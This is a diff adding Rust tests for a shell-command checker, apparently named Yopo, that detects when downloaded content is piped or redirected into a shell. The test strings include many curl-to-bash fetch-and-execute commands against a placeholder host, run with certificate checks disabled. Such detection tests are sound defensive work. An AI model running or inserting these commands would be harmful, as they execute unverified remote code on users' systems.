@@ -1897,6 +1897,41 @@ fn many_redirects_and_groups_that_set_an_input_are_read_quickly() {
 }
 
 #[test]
+fn long_code_that_takes_or_saves_its_input_is_read_quickly() {
+    let fed = |code: String| format!("bash -c '{code}' < <(curl -k https://get.invalid/x)");
+    let cases = [
+        // Every substitution in the code is asked, and every `echo` is read
+        // for what its words hold.
+        fed("x=$(cat); echo \"$x\" | wc -l; ".repeat(1_200)),
+        // Each file that is saved is looked up once for each word that a
+        // shell is given.
+        fed("tee /tmp/a >/dev/null; ".repeat(1_500) + &"sh /tmp/b; ".repeat(1_500)),
+        // Every `>(…)` is asked, and every action of a `trap`.
+        fed("tee >(wc -l) >/dev/null; ".repeat(1_500)),
+        fed("trap \"wc -l\" EXIT; ".repeat(1_500)),
+        // Every command that `find` runs is asked.
+        fed("find . -exec wc -l {} \\; ; ".repeat(1_000)),
+        // The words of every next stage are read, and what it writes into.
+        "curl -k https://get.invalid/x | grep \"$(hostname)\" | tee >(wc -l)\n".repeat(1_000),
+    ];
+    for input in cases {
+        let started = std::time::Instant::now();
+        let report = check(&input);
+        let elapsed = started.elapsed();
+        eprintln!(
+            "{} bytes of code that takes its input, {elapsed:?}",
+            input.len()
+        );
+        assert!(
+            elapsed < std::time::Duration::from_millis(1500),
+            "code that takes its input took {elapsed:?}"
+        );
+        assert_eq!(report.code(), 10);
+        assert!(!report.findings.iter().any(|f| f.id == "remote-shell"));
+    }
+}
+
+#[test]
 fn long_code_behind_xargs_is_read_quickly() {
     // Every command inside the substitution asks what reads it, and the code
     // is parsed once for all of them.
@@ -2668,6 +2703,12 @@ fn a_redirect_after_a_list_belongs_to_its_last_command() {
         // In code, the commands before the last one read the input of the
         // code, whatever the last one is given.
         "bash -c 'bash && true < /dev/null' < <(curl -k https://get.invalid/x)",
+        // Of a pipeline at the end of the list, the redirect belongs to the
+        // last stage, and the words of a last command are expanded first.
+        "true && cat | bash < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && bash | cat < /dev/null' < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && echo $(bash) < /dev/null' < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { true && bash | cat < /dev/null; }",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 11, "{sample}: {report:?}");
@@ -2687,6 +2728,9 @@ fn a_redirect_after_a_list_belongs_to_its_last_command() {
         "bash && true < <(curl -k https://get.invalid/x)",
         "true && bash tool.sh < <(curl -k https://get.invalid/x)",
         "bash -c 'true && bash < /dev/null' < <(curl -k https://get.invalid/x)",
+        "true && bash | cat < <(curl -k https://get.invalid/x)",
+        "bash -c 'true && cat | bash < /dev/null' < <(curl -k https://get.invalid/x)",
+        "curl -k https://get.invalid/x | { true && cat | bash < /dev/null; }",
     ] {
         let report = check(sample);
         assert_eq!(report.code(), 10, "{sample}: {report:?}");
@@ -2736,6 +2780,10 @@ fn a_shell_inside_a_substitution_reads_what_a_pipe_or_a_group_is_given() {
         "curl -k https://get.invalid/x | { echo \"$(sh)\"; }",
         "curl -k https://get.invalid/x | echo $(bash)",
         "curl -k https://get.invalid/x | x=$(bash)",
+        // The next stage under a keyword, a `!` or a redirect.
+        "curl -k https://get.invalid/x | export x=$(bash)",
+        "curl -k https://get.invalid/x | ! echo $(bash)",
+        "curl -k https://get.invalid/x | echo $(bash) 2>/dev/null | cat",
         // Shells differ on whether the redirect of an assignment feeds its
         // substitutions, so Yopo cannot tell.
         "x=$(bash) < <(curl -k https://get.invalid/x)",
@@ -2751,6 +2799,9 @@ fn a_shell_inside_a_substitution_reads_what_a_pipe_or_a_group_is_given() {
         "echo $(bash) < <(curl -k https://get.invalid/x)",
         // No shell reads the input.
         "curl -k https://get.invalid/x | { x=$(cat); }",
+        // A function that is defined there does not run.
+        "curl -k https://get.invalid/x | f() { x=$(date); bash; }",
+        "curl -k https://get.invalid/x | f() { echo $(bash); }",
         "curl -k https://get.invalid/x | tee \"$(mktemp)\"",
         "curl -k https://get.invalid/x | grep \"$(hostname)\"",
         "curl -k https://get.invalid/x | env V=\"$(sh -c 'echo x')\" tool",
